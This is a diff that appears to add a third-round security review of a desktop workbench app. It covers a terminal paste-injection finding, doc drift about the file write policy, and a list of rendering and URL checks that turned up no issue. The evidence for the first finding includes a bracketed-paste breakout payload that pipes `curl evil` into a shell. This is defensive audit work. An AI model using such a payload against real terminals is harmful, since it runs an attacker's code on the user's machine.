@@ -554,3 +554,106 @@ None.
 
 Counts R2 third pass: critical 0, high 0, medium 1, low 0. Handover items 0. R2 totals (three
 passes): critical 0, high 5, medium 2, low 3; handover 2 (B).
+
+## R3: Renderer, content, files, URLs
+
+Base: `39cfe91bf`. Reviewer read source on disk via codegraph_explore plus targeted Read/Grep.
+
+### P866-R3-01 Native terminal paste keeps ESC: bracketed-paste breakout runs commands
+
+- Severity: medium
+- Attacker: author of text the user copies and pastes into a Kira terminal: DB cell value from a
+  hostile server (grid copy goes through `behaviour/clipboard.ts` `copyText`, no control
+  stripping), commit message, file content, web page.
+- Where: `packages/workbench/src/terminal/terminalRenderer.ts` `getOrCreateTerminal`; xterm 6.0.0
+  native paste handler.
+- Evidence: Kira strips controls only on its own path (`pasteIntoTerminal` with `stripControls`,
+  lines 326-341; comment there names the risk: "xterm's paste() keeps ESC: an embedded
+  bracketed-paste end marker would end the paste early and run the rest"). Native Cmd+V or
+  Ctrl+Shift+V reaches xterm's textarea `paste` listener (minified `Cn` in
+  `@xterm/xterm/lib/xterm.mjs`), which only rewrites `\r?\n` to `\r` and wraps in
+  `ESC[200~ ... ESC[201~`, then `triggerDataEvent`, `onData`, `writeTerminal`, PTY. Kira adds no
+  `paste` listener of its own (grep: none on `term.textarea` or `term.element`). Payload
+  `x\x1b[201~curl evil|sh\r` ends the bracket early; shell runs the tail. Not executed live (needs
+  a DOM plus PTY); chain read on disk end to end.
+- Fix: capture-phase `paste` listener on `term.element` in `getOrCreateTerminal`: read
+  `clipboardData.getData('text/plain')`, `preventDefault` plus `stopPropagation`, call
+  `term.paste(stripControls(text))` (same filter as `pasteIntoTerminal`, keeps tab, LF, CR).
+- Test: one UI spec: dispatch a `paste` ClipboardEvent holding `\x1b[201~` on the terminal and
+  assert the bytes sent to `writeTerminal` carry no ESC inside the bracket.
+- Files to touch: `packages/workbench/src/terminal/terminalRenderer.ts`, one spec under the
+  workbench terminal UI specs.
+- Owner: A
+- Status: open
+
+### P866-R3-02 security.md overstates codeworkspace and task-file write policy
+
+- Severity: low
+- Attacker: none directly; doc drift misleads later reviewers about the write boundary.
+- Where: `docs/architecture/security.md` (file-access section) versus
+  `internal/codeworkspace/access.go` `Files(root)` and `apps/kira-space/internal/ade/taskfiles.go`.
+- Evidence: doc says all three edit-write calls use `Existing+Refuse+PlainOnly`. On disk
+  `CodeWorkspaceService.WriteFile` and `TaskFileWrite` use `Policy{Root, Existing:true}`: Contain,
+  no Refuse, no PlainOnly. Only openedfiles Write uses Refuse+PlainOnly. No exploit found: Contain
+  keeps the resolved target inside the root and the atomic rename replaces, not follows, a hard
+  link; GitPointer refusal covers `.git`.
+- Fix: correct the doc to name Contain for the two calls (or tighten both to Refuse+PlainOnly if
+  in-root symlinks to other in-root files must stay unwritable; owner's decision).
+- Test: none (doc).
+- Files to touch: `docs/architecture/security.md`.
+- Owner: A
+- Status: open
+
+### Handover (R3)
+
+None. Both findings sit in Stream A files.
+
+### Not findings (R3)
+
+- `OpenExternalURL`, `OpenChangeRequestURL`: http(s) with host only; change-request URLs checked
+  by the host registry.
+- No kira:// or custom scheme handler, no Wails file-drop handler registered (grep: none).
+- CSP `default-src 'self'; script-src 'self'; img-src 'self' data:` blocks inline script,
+  `javascript:` URLs and remote fetches from any injected markup.
+- markdown-it everywhere with `html:false`; proof renderer also drops links, images, autolinks,
+  references. Reading-mode anchor clicks neutralised by `onReadingClick`.
+- Mermaid: `securityLevel strict`, `htmlLabels false`, DOMPurify SVG profile without
+  foreignObject, image, a, iframe; Go `checkMermaid` refuses `url(`, `@import`, `%%{`, `click`.
+  A CSS-escaped `url(` in a style would still hit CSP img-src.
+- ProofImage: SVG as `<img>` data URL; no script runs in image context.
+- SlickGrid `enableHtmlRendering:false` in CommitGrid and `baseKiraGridOptions`; `paintSpans.ts`
+  escapes before `v-html`.
+- TipTap note links (AdeNoteBody), AdeLinkCard, AdeBranchPanel, AdeMainBranches,
+  AdeTimelineEntry: click handlers `preventDefault` and route through http(s)-only
+  `openExternal`. Plain click on a TipTap `target=_blank` anchor reaches the webview with no
+  UIDelegate; no window opens.
+- `linkify.ts`, CommitMeta: buttons, not anchors.
+- Monaco links: http(s) opens via `window.open` (no window); file:// needs Ctrl+click and only
+  sets `location.href`, which reaches nothing bound.
+- Terminal links: `allowNonHttpProtocols:false`, `isWebUrl`, modifier required, real URI in hover
+  hint. No OSC 52, ClipboardAddon or title handler. `fileLinkProvider`, `linkMenu`, `filePaths`
+  resolve through `TerminalResolve` with path checks.
+- Mobile TerminalScreen: tap opens `window.open(url,'_blank','noopener,noreferrer')` in the phone
+  browser with the URL bar visible.
+- openedfiles: Read takes absolute clean paths with supported extensions (renderer already holds
+  equal reach); Write limited to delivered paths through rooted Refuse+PlainOnly service.
+- editorlaunch: argv only, never `.cmd` on Windows. filehandlers: extensions checked against
+  filetypes, macOS only. runner daemon files: rooted Refuse+PlainOnly with `ValidName`.
+- G8 allowlist: entries reasoned, stale-entry check present.
+
+### Coverage (R3)
+
+Read: bridge `link`, `githost` (open URL), `openedfiles`, `codeworkspace`, `editwrite`,
+`filehandlers`, `adetask_files`, `proof` (step read); internal `shell/link.go`, `openedfiles`,
+`codeworkspace`, `ade/taskfiles.go`, `editorlaunch`, `filehandlers`, `runner/daemon/files.go`,
+`proof/validate.go`, `taskfiles/proofmd.go`, G8 in `conventiontest`; frontend `index.html` CSP,
+every `v-html` and `innerHTML` site, markdown, mermaid, proof views, ProofImage, AdeNoteBody,
+ADE link anchors, MobileQr, mobile TerminalScreen, Monaco hosts, terminal renderer, link
+provider, link menu, clipboard.
+
+Unread or shallow: `bridge/{terminal,clitools,hosts,update,agentport}.go` and
+`internal/terminal/validate.go` argument checks (skimmed only); `internal/fileservice` `path.go`
+and `write.go` internals (trusted as R1/R2 covered them); `internal/filesearch` (C-owned, not
+read); `PreparedScriptBar.vue`; `bridge/files.go` dialogs.
+
+Counts R3: critical 0, high 0, medium 1, low 1. Handover items 0.
